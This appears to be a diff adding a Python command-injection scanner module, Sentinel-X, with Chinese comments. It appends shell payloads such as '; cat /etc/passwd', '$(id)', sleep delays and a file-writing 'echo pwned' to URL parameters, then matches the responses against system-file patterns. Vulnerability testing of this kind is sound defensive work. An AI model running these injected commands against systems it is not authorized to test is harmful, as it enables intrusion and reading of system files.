@@ -1,0 +1,161 @@
+"""
+Sentinel-X 命令执行检测引擎
+支持：回显检测、时间盲注、写文件验证
+多平台：Linux/Windows
+"""
+
+import asyncio
+import re
+import time
+import urllib.parse
+from typing import Dict, Any, Optional
+
+import aiohttp
+
+from core.vuln_engine.base_engine import BaseVulnEngine
+from utils.logger import get_logger
+
+logger = get_logger(__name__)
+
+
+class CommandExecutionEngine(BaseVulnEngine):
+    """命令执行检测引擎"""
+
+    def __init__(self):
+        super().__init__()
+        self.vuln_name = "命令执行"
+        self.level = "严重"
+
+        # 回显 payload
+        self.echo_payloads = [
+            # Linux
+            "; id", "| id", "&& id", "|| id", "`id`", "$(id)",
+            "; whoami", "| whoami", "&& whoami",
+            "; cat /etc/passwd", "| cat /etc/passwd",
+            # Windows
+            "; type C:\\Windows\\win.ini", "| type C:\\Windows\\win.ini",
+            "&& type C:\\Windows\\win.ini", "; ipconfig", "| ipconfig",
+        ]
+
+        # 时间盲注 payload
+        self.time_payloads = [
+            ("; sleep 5", 5),
+            ("| sleep 5", 5),
+            ("&& sleep 5", 5),
+            ("'; ping -n 6 127.0.0.1", 5),  # Windows
+        ]
+
+        # 回显特征
+        self.echo_patterns = [
+            r"uid=\d+\([^)]*\)",
+            r"gid=\d+\([^)]*\)",
+            r"groups=\d+",
+            r"root:.*:0:0:",
+            r"\[fonts\]",
+            r"\[extensions\]",
+            r"Windows IP Configuration",
+            r"Ethernet adapter",
+            r"Windows \[Version",
+        ]
+
+    async def scan(self, target: str, options: Optional[Dict[str, Any]] = None) -> Dict[str, Any]:
+        options = options or {}
+        timeout = options.get("timeout", 10)
+        user_agent = options.get("user_agent", "Mozilla/5.0")
+
+        params = self._extract_params(target)
+        if not params:
+            return self.build_result(target, None, 0, detail="未发现可测试参数")
+
+        headers = {"User-Agent": user_agent, "Accept": "*/*"}
+        timeout_obj = aiohttp.ClientTimeout(total=timeout)
+
+        async with aiohttp.ClientSession(headers=headers, timeout=timeout_obj) as session:
+            for param, value in params.items():
+                # 1. 回显检测
+                result = await self._test_echo(session, target, param, value)
+                if result:
+                    return result
+
+                # 2. 时间盲注检测
+                result = await self._test_time_based(session, target, param, value)
+                if result:
+                    return result
+
+                # 3. 写文件验证
+                result = await self._test_write_file(session, target, param, value)
+                if result:
+                    return result
+
+        return self.build_result(target, None, 0, detail="未发现命令执行")
+
+    async def _test_echo(self, session, target, param, value):
+        """回显检测"""
+        for payload in self.echo_payloads:
+            test_url = self._replace_param(target, param, value + payload)
+            resp_text, _ = await self._fetch(session, test_url)
+            if resp_text:
+                for pattern in self.echo_patterns:
+                    if re.search(pattern, resp_text, re.IGNORECASE):
+                        evidence = {
+                            "param": param,
+                            "payload": payload,
+                            "response_snippet": resp_text[:500],
+                        }
+                        return self.build_result(target, evidence, 0.9, detail="命令执行回显")
+        return None
+
+    async def _test_time_based(self, session, target, param, value):
+        """时间盲注检测"""
+        for payload, delay in self.time_payloads:
+            start = time.time()
+            test_url = self._replace_param(target, param, value + payload)
+            await self._fetch(session, test_url)
+            elapsed = time.time() - start
+
+            if elapsed >= delay:
+                evidence = {
+                    "param": param,
+                    "payload": payload,
+                    "elapsed_seconds": round(elapsed, 2),
+                }
+                return self.build_result(target, evidence, 0.85, detail="命令执行时间盲注")
+        return None
+
+    async def _test_write_file(self, session, target, param, value):
+        """写文件验证（尝试写入随机文件）"""
+        import random
+        import string
+
+        filename = "".join(random.choices(string.ascii_lowercase + string.digits, k=8)) + ".txt"
+        payload = f"; echo pwned > {filename}; cat {filename}"
+        test_url = self._replace_param(target, param, value + payload)
+        resp_text, _ = await self._fetch(session, test_url)
+
+        if resp_text and "pwned" in resp_text:
+            evidence = {
+                "param": param,
+                "payload": payload,
+                "response_snippet": resp_text[:500],
+            }
+            return self.build_result(target, evidence, 0.95, detail="命令执行写文件验证成功")
+        return None
+
+    async def _fetch(self, session, url):
+        try:
+            async with session.get(url) as resp:
+                return await resp.text(errors='ignore'), resp.status
+        except Exception:
+            return None, 0
+
+    def _extract_params(self, url):
+        parsed = urllib.parse.urlparse(url)
+        params = urllib.parse.parse_qs(parsed.query)
+        return {k: v[0] if isinstance(v, list) else v for k, v in params.items()}
+
+    def _replace_param(self, url, param, value):
+        parsed = urllib.parse.urlparse(url)
+        params = urllib.parse.parse_qs(parsed.query)
+        params[param] = [value]
+        new_query = urllib.parse.urlencode(params, doseq=True)
+        return urllib.parse.urlunparse(parsed._replace(query=new_query))
